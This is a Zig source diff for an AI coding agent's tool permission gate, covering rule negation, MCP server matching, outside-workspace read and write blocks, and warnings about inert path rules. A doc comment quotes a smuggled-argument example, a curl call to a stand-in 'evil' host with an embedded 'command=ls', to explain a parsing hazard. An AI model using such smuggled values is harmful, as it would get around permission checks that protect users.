+        // namespace fold is shared: a rule the gate no longer honours must
+        // not be reported as the one that decided the call.
+        var abs_buf: [std.fs.max_path_bytes]u8 = undefined;
+        var real_buf: [std.fs.max_path_bytes]u8 = undefined;
+        const call_path: ?[]const u8 = if (self.anyNegation())
+            callPath(&abs_buf, &real_buf, cwd, args, .blob)
+        else
+            null;
         var remaining = self.rules.items.len;
         while (remaining > 0) {
             remaining -= 1;
             const rule = &self.rules.items[remaining];
-            if (!ruleMatches(rule, cwd, call_tool, args, .blob)) continue;
+            if (!ruleMatches(rule, cwd, call_tool, args, .blob, .{})) continue;
+            if (call_path) |path| {
+                if (rule.args_contains.len > 0 and
+                    self.negationCarvesOut(cwd, call_tool, remaining, path)) continue;
+            }
             return .{ .index = remaining, .rule = rule };
         }
         return null;
@@ -831,7 +1404,19 @@ pub const Store = struct {
     /// nothing matches. The returned `match.rule` borrows a pointer into
     /// `self.rules.items` (same lifetime contract as `match`).
     pub fn decide(self: *const Store, cwd: []const u8, tool: []const u8, args: []const u8) ?DecideResult {
-        return self.decideForm(cwd, tool, args, .blob);
+        return self.decideForm(cwd, tool, args, .blob, .{});
+    }
+
+    /// `decide` for a caller that knows more about the call than its name --
+    /// today, which MCP server really provides the tool. See `CallContext`.
+    pub fn decideCall(
+        self: *const Store,
+        cwd: []const u8,
+        tool: []const u8,
+        args: []const u8,
+        call: CallContext,
+    ) ?DecideResult {
+        return self.decideForm(cwd, tool, args, .blob, call);
     }
 
     /// permissions-settings-002: decide a call whose payload is a BARE shell
@@ -842,7 +1427,7 @@ pub const Store = struct {
     /// `curl http://evil/x,command=ls` for a blob carrying `command=ls` and
     /// then judges a command the shell will never run.
     pub fn decideRawCommand(self: *const Store, cwd: []const u8, tool: []const u8, command: []const u8) ?DecideResult {
-        return self.decideForm(cwd, tool, command, .raw_command);
+        return self.decideForm(cwd, tool, command, .raw_command, .{});
     }
 
     fn decideForm(
@@ -851,6 +1436,7 @@ pub const Store = struct {
         tool: []const u8,
         args: []const u8,
         form: ArgsForm,
+        call: CallContext,
     ) ?DecideResult {
         // `addRule` canonicalizes the tool name of every rule that enters the
         // store, so the LOOKUP has to canonicalize too or the two sides live
@@ -868,15 +1454,69 @@ pub const Store = struct {
         // `agent_tools.canonicalToolNameForArgs`), so folding it onto `Agent`
         // here would let an `Agent` allow rule cover task bookkeeping.
         const call_tool = tool_name_map.canonicalCallName(tool);
+        // The `!` carve-out needs the one path the call touches, which only
+        // exists for a file tool. Resolved at most once, and only when the
+        // store actually holds a negation.
+        var abs_buf: [std.fs.max_path_bytes]u8 = undefined;
+        var real_buf: [std.fs.max_path_bytes]u8 = undefined;
+        const call_path: ?[]const u8 = if (self.anyNegation())
+            callPath(&abs_buf, &real_buf, cwd, args, form)
+        else
+            null;
+
         const order = [_]Action{ .deny, .ask, .allow };
         for (order) |want| {
             for (self.rules.items, 0..) |*rule, index| {
                 if (rule.action != want) continue;
-                if (!ruleMatches(rule, cwd, call_tool, args, form)) continue;
+                if (!ruleMatches(rule, cwd, call_tool, args, form, call)) continue;
+                if (call_path) |path| {
+                    if (rule.args_contains.len > 0 and
+                        self.negationCarvesOut(cwd, call_tool, index, path)) continue;
+                }
                 return .{ .action = want, .match = .{ .index = index, .rule = rule } };
             }
         }
         return null;
+    }
+
+    /// True when a settings `permissions.allow` entry in scope for `cwd`
+    /// names `tool` BARE -- the tool name with no parenthesised content at
+    /// all -- and so pre-approves it outside the working directories.
+    ///
+    /// Docs (permissions, "Allow a file tool outside the working
+    /// directories"): "With an `Edit(*)`, `Write(*)`, or `NotebookEdit(*)`
+    /// allow rule, you pre-approve the tool only in the working directories.
+    /// To pre-approve paths outside them too, write the bare name of each
+    /// tool you want, such as `Edit` or `Read`." So the two spellings are NOT
+    /// interchangeable, and this is the predicate that tells them apart --
+    /// via `Rule.widens_outside_workspace`, because `args_contains` cannot:
+    /// the rule-string grammar collapses an empty and a `*` content to the
+    /// same tool-wide rule (`permission_rule_string.parse`), which is right
+    /// for matching and loses exactly the distinction this grant turns on.
+    ///
+    /// Deliberately NOT `decide`: `decide` answers "is this call permitted",
+    /// which both spellings answer yes to. This answers the narrower "did the
+    /// operator write the form that carries the outside-the-workspace grant",
+    /// which is a question about the rule's TEXT and about where it was
+    /// written -- `--allowedTools Write` and `allowed-tools: Write` share the
+    /// grammar but not the grant. See `RuleOrigin`.
+    ///
+    /// "the bare name of each tool you want" is per tool, so the match is on
+    /// the canonical tool name only -- no family substitution (a bare `Edit`
+    /// does not widen `Write`; `ruleToolCovers` already restricts that
+    /// substitution to rules that carry content) and no glob, so a blanket
+    /// `allow: ["*"]` cannot grant it either.
+    pub fn widensToolOutsideWorkspace(self: *const Store, cwd: []const u8, tool: []const u8) bool {
+        const call_tool = tool_name_map.canonicalCallName(tool);
+        for (self.rules.items) |*rule| {
+            if (rule.action != .allow) continue;
+            if (!rule.widens_outside_workspace) continue;
+            if (rule.args_contains.len != 0) continue;
+            if (!std.mem.eql(u8, rule.tool, call_tool)) continue;
+            if (!scopeMatches(rule.scope, cwd)) continue;
+            return true;
+        }
+        return false;
     }
 
     /// Skill-tool permission decision (skills-02). Mirrors `decide`'s
@@ -982,21 +1622,68 @@ fn isFilePatternTool(tool: []const u8) bool {
     return false;
 }
 
+/// Is `content` a gitignore `!` negation for `tool`? See `Rule.negated`.
+///
+/// A bare `!` is NOT one: it carries no pattern, so reading it as a negation
+/// would turn it into an entry that cancels everything. Left literal, it
+/// matches nothing, which is the fail-closed direction.
+fn isNegationContent(tool: []const u8, content: []const u8) bool {
+    return isFilePatternTool(tool) and content.len > 1 and content[0] == '!';
+}
+
+/// The path pattern a negation entry carries: its content past the `!`, with
+/// any `//`, `~/` or `/` anchor stripped.
+///
+/// Documented (permissions, "Special characters and `!` negation"): "Claude
+/// Code reads a `!` pattern relative to the current directory even when `/`,
+/// `~/`, or `//` follows the `!`, so the pattern can't reach a rule anchored
+/// with one of those prefixes." Stripping the anchor here is what makes the
+/// pattern cwd-relative; `patternIsCwdRelativeForm` is the other half, which
+/// keeps it from reaching an anchored rule.
+fn negationPattern(content: []const u8) []const u8 {
+    var pattern = content[1..];
+    if (std.mem.startsWith(u8, pattern, "~/")) pattern = pattern[2..];
+    while (pattern.len > 0 and isPathSep(pattern[0])) pattern = pattern[1..];
+    return pattern;
+}
+
+/// Is `pattern` one of the two forms a `!` negation can carve out of -- a
+/// `path` or `./path` relative pattern? A `/path`, `~/path` or `//path`
+/// pattern is anchored at a place the negation cannot name, so it is out of
+/// reach ("`Read(!~/notes/public/**)` carves nothing out of
+/// `Read(~/notes/**)`").
+fn patternIsCwdRelativeForm(pattern: []const u8) bool {
+    if (pattern.len == 0) return false;
+    if (pattern[0] == '~') return false;
+    return !isPathAbsolute(pattern);
+}
+
+/// Is this content one of the two forms `expandRuleTilde` actually rewrites
+/// -- `~` or `~/...` on a file-pattern tool?
+///
+/// Split out of `expandRuleTilde` because the ANSWER, not just the rewrite,
+/// is needed at the call site: a rewritten content is an absolute filesystem
+/// path, so `addRuleFlagged` has to give it `PatternAnchor.filesystem_root`
+/// rather than the anchor its settings source would otherwise carry. Reading
+/// the condition in two places would let the two drift and silently
+/// re-anchor a home-relative rule at its settings directory.
+///
+/// An unhandled tilde variant (`~user`, `~+`, `~-` --
+/// `path_utils.hasTildeVariant`'s domain) is deliberately not one of them: it
+/// is left literal to avoid a TOCTOU mismatch with what the shell would
+/// actually resolve.
+fn expandRuleTildeApplies(tool: []const u8, content: []const u8) bool {
+    if (!isFilePatternTool(tool)) return false;
+    return std.mem.eql(u8, content, "~") or std.mem.startsWith(u8, content, "~/");
+}
+
 /// Expand a leading `~`/`~/` in file-pattern-tool rule content to the real
-/// home directory. Every other case (a non-file-pattern tool, content that
-/// does not start with `~`, or an unhandled tilde variant like `~user`/`~+`/
-/// `~-` -- `path_utils.hasTildeVariant`'s domain, left literal to avoid a
-/// TOCTOU mismatch with what the shell would actually resolve) is returned as
-/// a plain dupe so the caller always owns the result uniformly. On a
-/// HOME-resolution failure (rare: HOME unset), the content is stored
+/// home directory. Every other case (see `expandRuleTildeApplies`) is
+/// returned as a plain dupe so the caller always owns the result uniformly.
+/// On a HOME-resolution failure (rare: HOME unset), the content is stored
 /// unexpanded rather than failing the whole `addRule` call.
 fn expandRuleTilde(allocator: std.mem.Allocator, tool: []const u8, content: []const u8) ![]u8 {
-    if (!isFilePatternTool(tool)) return allocator.dupe(u8, content);
-    if (content.len == 0 or content[0] != '~') return allocator.dupe(u8, content);
-    if (!(std.mem.eql(u8, content, "~") or std.mem.startsWith(u8, content, "~/"))) {
-        // ~user / ~+ / ~- and similar (path_utils.hasTildeVariant's domain).
-        return allocator.dupe(u8, content);
-    }
+    if (!expandRuleTildeApplies(tool, content)) return allocator.dupe(u8, content);
     const home = path_utils.getHomeDir(allocator) catch return allocator.dupe(u8, content);
     defer allocator.free(home);
     if (std.mem.eql(u8, content, "~")) return allocator.dupe(u8, home);
@@ -1189,6 +1876,73 @@ fn disableBypassValue(doc: std.json.Value) bool {
     };
 }
 
+/// `permissions.blockWritesOutsideWorkingDirectories` from ANY settings
+/// scope: managed policy, `--settings`, user, project or local.
+///
+/// Documented (permissions, "Block file-tool reads and writes outside the
+/// working directories"): with the key `true`, "the `Write`, `Edit`, and
+/// `NotebookEdit` tools refuse writes there" -- "in every permission mode,
+/// including `bypassPermissions`". It is the key that takes the bare-name
+/// allow grant back, which is exactly what the docs' own warning beside that
+/// grant says to use: "Don't rely on a file-tool `(*)` allow rule to keep the
+/// tool in the working directories ... Instead, block file-tool reads and
+/// writes outside the working directories."
+///
+/// Union across scopes, not last-wins: the key only ever RESTRICTS, so a
+/// scope that sets it cannot be undone by a scope that leaves it out. A
+/// malformed or unreadable source contributes nothing rather than failing the
+/// read.
+pub fn blockWritesOutsideWorkingDirectories(
+    allocator: std.mem.Allocator,
+    cwd: []const u8,
+    flag_path: ?[]const u8,
+) bool {
+    return permissionsFlagSetAnyScope(allocator, cwd, flag_path, "blockWritesOutsideWorkingDirectories");
+}
+
+/// `permissions.blockReadsOutsideWorkingDirectories` from ANY settings scope,
+/// the read-side twin of `blockWritesOutsideWorkingDirectories`.
+///
+/// Documented in the same section: with the key `true`, "the file tools
+/// refuse reads there, apart from files Claude Code itself needs" -- again
+/// "in every permission mode, including `bypassPermissions`". It is the key
+/// that takes the bare `Read`/`Grep`/`Glob` allow grant back, so it is read
+/// here and threaded to `agent_tools.bareAllowRuleWidensTool` exactly as the
+/// write-side key is.
+pub fn blockReadsOutsideWorkingDirectories(
+    allocator: std.mem.Allocator,
+    cwd: []const u8,
+    flag_path: ?[]const u8,
+) bool {
+    return permissionsFlagSetAnyScope(allocator, cwd, flag_path, "blockReadsOutsideWorkingDirectories");
+}
+
+/// Does any settings scope set `permissions.<key>` to a true value?
+///
+/// Union across scopes, not last-wins, for the reason the two callers above
+/// document: a key that only ever RESTRICTS cannot be undone by a scope that
+/// leaves it out. Both spellings the two keys accept in the wild (a JSON
+/// `true` and the string `"true"`) count; anything else does not.
+fn permissionsFlagSetAnyScope(
+    allocator: std.mem.Allocator,
+    cwd: []const u8,
+    flag_path: ?[]const u8,
+    key: []const u8,
+) bool {
+    for (settings_sources.sourceOrder()) |source| {
+        var parsed = (settings_sources.readSource(allocator, cwd, source, flag_path) catch null) orelse continue;
+        defer parsed.deinit();
+        const perms = settings_sources.getObject(parsed.value, "permissions") orelse continue;
+        const value = perms.object.get(key) orelse continue;
+        switch (value) {
+            .bool => |b| if (b) return true,
+            .string => |s| if (std.ascii.eqlIgnoreCase(std.mem.trim(u8, s, " \t"), "true")) return true,
+            else => {},
+        }
+    }
+    return false;
+}
+
 /// config-layout-13: read `permissions.additionalDirectories` across every
 /// disk source (union, not override -- it is a permission-WIDENING list, so
 /// every source's entries apply, matching how the allow/deny/ask arrays are
@@ -1222,6 +1976,25 @@ pub fn readAdditionalDirectoriesFromSettings(allocator: std.mem.Allocator, cwd: 
     return out.toOwnedSlice(allocator);
 }
 
+/// Does `command` match `content` the way an ALLOW rule's content matches it?
+///
+/// The public seam for a setting that borrows the `Bash(...)` rule-body
+/// grammar without living in the rule store -- `sandbox.excludedCommands`,
+/// whose documented syntax is "the same syntax as a `Bash(...)` permission
+/// rule, where a pattern with no wildcard is an exact match".
+///
+/// `.allow` is the right action to borrow, and not an arbitrary choice: an
+/// `excludedCommands` entry GRANTS something (it takes the call out of the
+/// sandbox), so it must inherit both of the allow side's fail-closed rules --
+/// a command carrying a substitution, separator or redirection matches
+/// nothing (`hasCommandInjection`), and the deny-side wrapper normalisation
+/// that would let `sudo docker ...` match `docker *` is not applied.
+pub fn allowRuleContentMatchesCommand(command: []const u8, content: []const u8) bool {
+    const trimmed_content = std.mem.trim(u8, content, " \t\r\n");
+    if (trimmed_content.len == 0) return false;
+    return commandMatchesContent(.allow, std.mem.trim(u8, command, " \t\r\n"), trimmed_content);
+}
+
 /// Shared predicate: does `rule` apply to `tool`/`args` in `cwd`?
 /// `args_contains.len == 0` is the tool-wide form (matches any args), mirroring
 /// the reference's `ruleContent === undefined`.
@@ -1231,12 +2004,52 @@ fn ruleMatches(
     tool: []const u8,
     args: []const u8,
     form: ArgsForm,
+    call: CallContext,
 ) bool {
+    // A `!` negation decides nothing by itself; it only removes paths from
+    // the entries above it (`Store.negationCarvesOut`). See `Rule.negated`.
+    if (rule.negated) return false;
     if (!scopeMatches(rule.scope, cwd)) return false;
-    if (!ruleToolCovers(rule, tool)) return false;
+    if (!ruleToolCovers(rule, tool, call)) return false;
+    var anchor_buf: [std.fs.max_path_bytes]u8 = undefined;
     if (rule.args_contains.len > 0 and
-        !contentMatches(rule.action, tool, rule.args_contains, cwd, args, form)) return false;
+        !contentMatches(rule.action, tool, rule.args_contains, cwd, ruleAnchorDir(rule, cwd, &anchor_buf), args, form)) return false;
     return true;
+}
+
+/// The directory a single leading slash in `rule`'s file pattern resolves
+/// against. See `PatternAnchor` for the documented table this switch is one
+/// line per row of.
+///
+/// `settings_directory` reads the directory off `Rule.source_path`, which is
+/// the settings file this rule was loaded from
+/// (`settings_sources.sourcePath`). A rule with no source path on it -- an
+/// inline `--settings '{...}'` JSON payload, a test fixture -- has no
+/// directory to name, and falls back to the working directory: the
+/// documented default for every source that is not a settings FILE, and the
+/// one anchor that cannot reach outside the session's own tree.
+///
+/// That directory must come back ABSOLUTE, which is why this takes a buffer.
+/// `sourcePath(.flag)` hands back the operator's `--settings` value verbatim
+/// (`settings_sources.sourcePath`), so `--settings cfg/policy.json` gives a
+/// relative `cfg`, and `--settings policy.json` no directory at all. A
+/// relative anchor names no directory for `pathPatternMatches` to resolve
+/// against, and its documented fallback there is to read the pattern as the
+/// filesystem path it looks like -- so the `<directory of file>/path` row was
+/// not applied at all: `deny: ["Read(/vault/**)"]` in that file left
+/// `<cwd>/cfg/vault/` open and "protected" an unrelated `/vault/` instead.
+/// A relative source path resolves against `cwd`, the directory the operator
+/// typed the flag in, which is the only directory it could have meant.
+fn ruleAnchorDir(rule: *const Rule, cwd: []const u8, buf: *[std.fs.max_path_bytes]u8) []const u8 {
+    return switch (rule.pattern_anchor) {
+        .working_directory => cwd,
+        .filesystem_root => "/",
+        .settings_directory => blk: {
+            const dir = std.fs.path.dirname(rule.source_path) orelse break :blk cwd;
+            if (isPathAbsolute(dir)) break :blk dir;
+            break :blk resolveLexical(buf, cwd, dir) orelse cwd;
+        },
+    };
 }
 
 /// The built-in tools an `Edit(path)` rule governs.
@@ -1265,6 +2078,146 @@ const READ_FAMILY_CALLS = [_][]const u8{ "Read", "NotebookRead", "Grep", "Glob" 
 /// add a separate `Edit` rule read as superfluous.
 const READ_DENY_ALSO_BLOCKS = [_][]const u8{ "Edit", "Write", "MultiEdit" };
 
+/// The tools whose PATH-scoped rule form the docs make inert.
+///
+/// Documented (permissions, "`Write(path)`, `Glob(path)`, and `Grep(path)`
+/// rules don't match"): "Claude Code checks file permissions against
+/// `Edit(path)` and `Read(path)` rules. It accepts a rule with a path other
+/// than `*` for one of the tools below but doesn't match a read, search, or
+/// edit against it. A `Grep(docs/**)` deny rule doesn't stop Grep from
+/// searching `docs`. Write the `Edit` or `Read` rule in its place: **`Write`,
+/// `NotebookEdit`, or legacy `MultiEdit`**: use `Edit(docs/**)` in place of
+/// `Write(docs/**)`. **`Glob` or `Grep`**: use `Read(docs/**)` in place of
+/// `Grep(docs/**)`."
+///
+/// It is the one place in this gate where a DENY is deliberately let through,
+/// so the reason has to be good: an operator who writes `Grep(docs/**)`
+/// believes a directory is closed, and the settings file that says so is the
+/// same settings file in both CLIs. Matching it here would mean a path is
+/// closed under zcode and open under the CLI the rules were written for --
+/// the rule set stops being portable, and the operator's belief stays wrong
+/// in exactly the environment they tested least. `Edit(...)` and `Read(...)`
+/// are the spellings that do cover these calls (`EDIT_FAMILY_CALLS`,
+/// `READ_FAMILY_CALLS`), and nothing about them changes.
+const INERT_PATH_RULE_TOOLS = [_][]const u8{ "Write", "NotebookEdit", "MultiEdit", "Glob", "Grep" };
+
+/// Is `rule` one of the path-scoped spellings `INERT_PATH_RULE_TOOLS`
+/// describes, which covers no call at all?
+///
+/// Four forms are NOT this, and each has its own documented meaning:
+///
+///   * a BARE tool name -- "To match every use of one of these tools
+///     regardless of path, write only the tool name". `allow: ["Write"]` has
+///     to keep granting Write;
+///   * `Tool(*)` -- the exemption is spelled out ("a rule with a path other
+///     than `*`"), and `permission_rule_string` already tells the two apart
+///     for `widensToolOutsideWorkspace`;
+///   * `Tool(param:value)` -- the separate "Match by input parameter" form,
+///     which is about an input field and not a path, so
+///     `deny: ["Grep(multiline:true)"]` keeps working. Read by shape only,
+///     through the one `splitParamRuleContent` every other caller uses;
+///   * content that does not read as a PATH at all -- see `contentIsPath`.
+///
+/// That last one is the whole reason this is a content test and not a
+/// tool-name test. The exemption is written about "a rule with a path other
+/// than `*`"; a separator-free pattern on a file tool is not a path rule,
+/// it is globbed unanchored against the call's OTHER arguments (the
+/// replacement text, the search pattern, the `content` field), which is what
+/// `pathContentMatches`'s `return argsMatch(content, args);` tail and
+/// `filePathIfPatternCovers`'s `null` both already say in this same file.
+/// Voiding `Write(*API_KEY*)`, `MultiEdit(*secret*)`, `Grep(TODO*)` or
+/// `Glob(*.pem)` would drop a guard, and a dropped guard on a deny rule is
+/// fail-OPEN -- the opposite of what the carve-out below is trading for.
+fn pathScopedRuleIsInert(rule: *const Rule) bool {
+    if (!inList(&INERT_PATH_RULE_TOOLS, rule.tool)) return false;
+    const content = std.mem.trim(u8, rule.args_contains, " \t");
+    if (content.len == 0) return false;
+    if (std.mem.eql(u8, content, "*")) return false;
+    if (splitParamRuleContent(content) != null) return false;
+    return contentIsPath(content);
+}
+
+/// Does this rule content read as a PATH pattern, rather than as free content
+/// globbed at the call's other arguments?
+///
+/// The test is a path separator, which is the same one
+/// `filePathIfPatternCovers` uses to decide its "no" carries an anchoring
+/// claim, the same one `pathContentMatches` uses to decide its anchored "no"
+/// is final, and the same one `pathPatternMatches` uses to pick its basename
+/// branch -- deliberately, so the four cannot drift apart.
+///
+/// Note what is NOT special-cased: a separator-free `**`. `deny: ["Write(**)"]`
+/// therefore keeps matching, by the unanchored glob, exactly as
+/// `deny: ["Write(*)"]` does. Reading it as a path instead would void a deny
+/// of everything, and between two defensible readings of one odd spelling the
+/// gate takes the closed one.
+fn contentIsPath(content: []const u8) bool {
+    return std.mem.indexOfAny(u8, content, "/\\") != null;
+}
+
+/// The spelling the docs tell an operator to write in place of an inert
+/// path-scoped rule: "**`Write`, `NotebookEdit`, or legacy `MultiEdit`**: use
+/// `Edit(docs/**)` in place of `Write(docs/**)`. **`Glob` or `Grep`**: use
+/// `Read(docs/**)` in place of `Grep(docs/**)`."
+fn inertPathRuleReplacement(tool: []const u8) []const u8 {
+    if (inList(&READ_FAMILY_CALLS, tool)) return "Read";
+    return "Edit";
+}
+
+/// Rules already warned about, so the same entry does not print once per
+/// settings reload (`/permissions add` flushes and reloads the whole store).
+/// Bounded and lossy on purpose: the ring only suppresses repeats, exactly as
+/// `settings_sources.warned_paths` does.
+var warned_inert_rules: [16]u64 = @splat(0);
+var warned_inert_next: usize = 0;
+
+/// Tell the operator, once, that a rule they wrote is in force nowhere.
+///
+/// The carve-out above is the one place this gate deliberately lets a DENY
+/// through, and the trade only pays if the operator hears about it: somebody
+/// whose settings carry `deny: ["Write(secret/**)"]` believes a directory is
+/// closed, and without this line the only evidence is a file that was
+/// written. The rule is still STORED, because `/permissions` has to show the
+/// entry that is really in their settings file -- so the warning is the only
+/// thing standing between a stored rule and a silently dropped guard.
+///
+/// A real stderr line rather than `std.log.debug` (which is what
+/// `noteDeadRule` uses for the two cases the docs call startup warnings),
+/// because this one reaches zcode-NATIVE surfaces with no upstream
+/// counterpart and so no portability argument: a
+/// `{zcode_home}/permissions/rules.tsv` row and `/permissions add deny Write
+/// docs/**` are written against zcode and nothing else.
+fn warnInertPathRule(rule: *const Rule) void {
+    var hasher = std.hash.Wyhash.init(0);
+    hasher.update(rule.action.toString());
+    hasher.update(rule.tool);
+    hasher.update(rule.args_contains);
+    hasher.update(rule.source_label);
+    const key = hasher.final() | 1;
+    for (warned_inert_rules) |seen| if (seen == key) return;
+    warned_inert_rules[warned_inert_next % warned_inert_rules.len] = key;
+    warned_inert_next += 1;
+    writeInertPathRuleWarning(std_io.stderrWriter(), rule) catch {};
+}
+
+/// The warning line itself, split out so a test can read the text a real run
+/// prints instead of asserting on the process's stderr. `out` is generic
+/// because `std_io.stderrWriter()` is a duck-typed facade and not a
+/// `*std.Io.Writer`; both answer `print`.
+fn writeInertPathRuleWarning(out: anytype, rule: *const Rule) !void {
+    try out.print(
+        "zcode: warning: {s} rule '{s}({s})' ({s}) names a path for a tool whose path rules are not matched; write '{s}({s})' instead. This rule matches nothing.\n",
+        .{
+            rule.action.toString(),
+            rule.tool,
+            rule.args_contains,
+            rule.source_label,
+            inertPathRuleReplacement(rule.tool),
+            rule.args_contains,
+        },
+    );
+}
+
 fn inList(list: []const []const u8, tool: []const u8) bool {
     for (list) |t| {
         if (std.mem.eql(u8, t, tool)) return true;
@@ -1274,7 +2227,8 @@ fn inList(list: []const []const u8, tool: []const u8) bool {
 
 /// Does `rule` govern a call to `tool`?
 ///
-/// Exact (and MCP-glob) tool equality first -- `toolMatches` -- then the two
+/// The documented inert spellings first (`pathScopedRuleIsInert`), then exact
+/// (and MCP-glob) tool equality -- `toolMatches` -- then the two
 /// documented file-tool FAMILIES. The family expansion is deliberately
 /// restricted to rules that carry path content: a BARE tool name is
 /// documented as "match all uses of a tool" for that one tool ("To match
@@ -1289,8 +2243,11 @@ fn inList(list: []const []const u8, tool: []const u8) bool {
 /// every tool that could change `x`. Without that cascade,
 /// `deny: ["Read(secret/**)"]` plus `allow: ["Write"]` let `Write` create
 /// `secret/leak.txt`.
-fn ruleToolCovers(rule: *const Rule, tool: []const u8) bool {
-    if (toolMatches(rule.action, rule.tool, tool)) return true;
+fn ruleToolCovers(rule: *const Rule, tool: []const u8, call: CallContext) bool {
+    // Before the name check, not after: the inert spellings are inert even
+    // against their OWN tool, which is the whole content of the warning.
+    if (pathScopedRuleIsInert(rule)) return false;
+    if (toolMatchesCall(rule.action, rule.tool, tool, call)) return true;
     if (rule.args_contains.len == 0) return false;
     if (std.mem.eql(u8, rule.tool, "Edit")) return inList(&EDIT_FAMILY_CALLS, tool);
     if (std.mem.eql(u8, rule.tool, "Read")) {
@@ -1311,6 +2268,36 @@ pub const ArgsForm = enum {
     /// A bare shell command string. No named argument can be mined from it;
     /// the whole text IS the command.
     raw_command,
+};
+
+/// What the caller knows about the CALL that the rule grammar cannot derive
+/// from its tool name. Every field is optional and the zero value reproduces
+/// the name-only behaviour exactly, so a surface that has nothing to add says
+/// nothing.
+pub const CallContext = struct {
+    /// For an MCP call: the server segment the canonical tool name was
+    /// actually built from -- `mcp_name.normalizeNameForMCP(<configured
+    /// server name>)` -- when this session could identify the server.
+    ///
+    /// `mcp__<server>` as an ALLOW rule means "any tool provided by the
+    /// `<server>` server" (permissions, MCP), and that is a question about
+    /// the configured servers, not about the name. `buildMcpToolName` is
+    /// one-way: `mcp__reports__v2__write_probe` splits to server `reports`
+    /// while the server is configured as `reports__v2`, and
+    /// `mcp__my_server__write_probe` splits to `my_server` while the server
+    /// is configured as `my.server`. Without the real server segment the gate
+    /// cannot tell the documented non-match from a match -- "the bare
+    /// `mcp__reports__v2` and the shorter `mcp__reports` don't match its tools
+    /// as allow rules, because Claude Code reads both as rules for a server
+    /// named `reports`" -- and it would auto-approve on a rule the docs say
+    /// grants nothing, which is the one direction a permission gate may never
+    /// drift.
+    ///
+    /// Deny and ask rules never read this: "As a deny or ask rule, though,
+    /// each of those two names also covers every tool of the `reports__v2`
+    /// server." The asymmetry is deliberate and both halves of it fail
+    /// closed.
+    mcp_server: ?[]const u8 = null,
 };
 
 fn parseScope(raw: []const u8) !ScopeSpec {
@@ -1410,18 +2397,41 @@ fn noteDeadRule(
 /// provided by the `puppeteer` server"), which carries no wildcard and so is
 /// not an unanchored glob.
 ///
-/// The deny/ask glob is the same one -- same implementation, same
-/// case-insensitivity -- that `agent_tools.denyRulesRemoveTool` applies when it
-/// drops a bare-deny matched tool from the ADVERTISED set, and that is
-/// deliberate: one spelling has to mean one thing in both places. When it did
-/// not, `deny: ["mcp__*"]` removed every MCP tool from the request (the removal
-/// pass globbed) while denying no call at all (this gate matched only a literal
-/// `*` or an MCP SERVER-level form, and `mcp__*` parses to server `*`, which
-/// failed the server equality check) -- so the tools stayed invokable by name
-/// while the admin watched them vanish from context. The case-insensitivity
-/// only ever widens a deny/ask rule, which is the safe direction; the allow
-/// branch below keeps every compare exact.
-fn toolMatches(action: Action, pattern: []const u8, tool: []const u8) bool {
+/// This is the ONE tool-position matcher in the tree:
+/// `agent_tools.denyRulesRemoveTool` calls it with `.deny` to decide whether a
+/// bare deny rule drops a tool from the ADVERTISED set, so one spelling means
+/// one thing in both seams by construction rather than by two implementations
+/// agreeing. The project has been bitten twice by letting them drift:
+/// `deny: ["mcp__*"]` once removed every MCP tool from the request while
+/// denying no call at all (the removal pass globbed; this gate matched only a
+/// literal `*` or an MCP server-level form, and `mcp__*` parses to server `*`,
+/// which failed the server equality check), and `deny: ["mcp__reports"]` once
+/// denied every CALL to a `reports__v2` server's tools while leaving all of
+/// them advertised (the removal pass was a full-name glob only, which
+/// `mcp__reports` is not, while this gate honours the documented server-level
+/// form). Both halves of a deny rule have to come from here.
+///
+/// The case-insensitivity only ever widens a deny/ask rule, which is the safe
+/// direction; the allow branch below keeps every compare exact.
+pub fn toolMatches(action: Action, pattern: []const u8, tool: []const u8) bool {
+    return toolMatchesCall(action, pattern, tool, .{});
+}
+
+/// Is `tool` inside the `mcp__…` namespace `pattern` names -- that is, does
+/// its canonical name continue past `pattern` at a `__` separator? Both sides
+/// are already known to be MCP names. Case-insensitive, like every other
+/// deny/ask compare here.
+fn mcpNamespacePrefixCovers(pattern: []const u8, tool: []const u8) bool {
+    // At least `__` plus one byte of name has to follow, or this is the exact
+    // comparison the caller already made.
+    if (tool.len <= pattern.len + "__".len) return false;
+    if (!std.ascii.eqlIgnoreCase(pattern, tool[0..pattern.len])) return false;
+    return std.mem.startsWith(u8, tool[pattern.len..], "__");
+}
+
+/// `toolMatches` with whatever the caller knows about the CALL beyond its
+/// name. Only the MCP server-level ALLOW form reads it; see `CallContext`.
+pub fn toolMatchesCall(action: Action, pattern: []const u8, tool: []const u8, call: CallContext) bool {
     if (std.mem.eql(u8, pattern, tool)) return true;
 
     const pattern_is_glob = std.mem.indexOfAny(u8, pattern, "*?") != null;
@@ -1439,9 +2449,18 @@ fn toolMatches(action: Action, pattern: []const u8, tool: []const u8) bool {
         const p = pattern_info orelse return false;
         const t = tool_info orelse return false;
         if (!std.mem.eql(u8, p.server, t.server)) return false;
-        const pt = p.tool orelse return true; // `mcp__server`: all its tools.
-        if (!pattern_is_glob) return false; // exact name; already compared above.
-        return globMatch(pt, t.tool orelse return false);
+        if (p.tool) |pt| {
+            if (!pattern_is_glob) return false; // exact name; already compared above.
+            return globMatch(pt, t.tool orelse return false);
+        }
+        // `mcp__<server>`: "any tool provided by the <server> server". WHICH
+        // server provided this tool is a registry question, not a string
+        // question -- see `CallContext.mcp_server`. When the caller resolved
+        // it, the rule has to name that server exactly; a `reports__v2`
+        // server's tool is not provided by a server called `reports`, however
+        // the one-way canonical name happens to split.
+        const resolved = call.mcp_server orelse return true;
+        return std.mem.eql(u8, p.server, resolved);
     }
 
     // deny / ask: "the pattern must match the full tool name", which covers
@@ -1450,6 +2469,15 @@ fn toolMatches(action: Action, pattern: []const u8, tool: []const u8) bool {
     if (globMatchCase(pattern, tool, true)) return true;
     const p = pattern_info orelse return false;
     const t = tool_info orelse return false;
+    // A glob-free deny/ask pattern is a NAMESPACE prefix, which is the other
+    // half of the documented asymmetry: "As a deny or ask rule, though, each
+    // of those two names also covers every tool of the `reports__v2` server."
+    // Both `mcp__reports` and `mcp__reports__v2` therefore reach
+    // `mcp__reports__v2__write_probe`, and no registry lookup is needed to
+    // know it -- unlike the allow direction, erring wide here fails closed.
+    // The boundary is the `__` separator the canonical scheme writes, so
+    // `mcp__kali__nmap_scan` still does not reach `mcp__kali__nmap_scan_x`.
+    if (!pattern_is_glob and mcpNamespacePrefixCovers(pattern, tool)) return true;
     // A glob in the SERVER segment is legal for deny/ask, so `mcp__*` refuses
     // an MCP call even when the full-name glob above cannot reach it (it
     // cannot for the server-level `mcp__*` spelling, whose tool component is
@@ -1573,11 +2601,18 @@ fn isDomainRule(tool: []const u8, content: []const u8) bool {
 /// Does `content` (a rule's `args_contains`, never empty here) match this
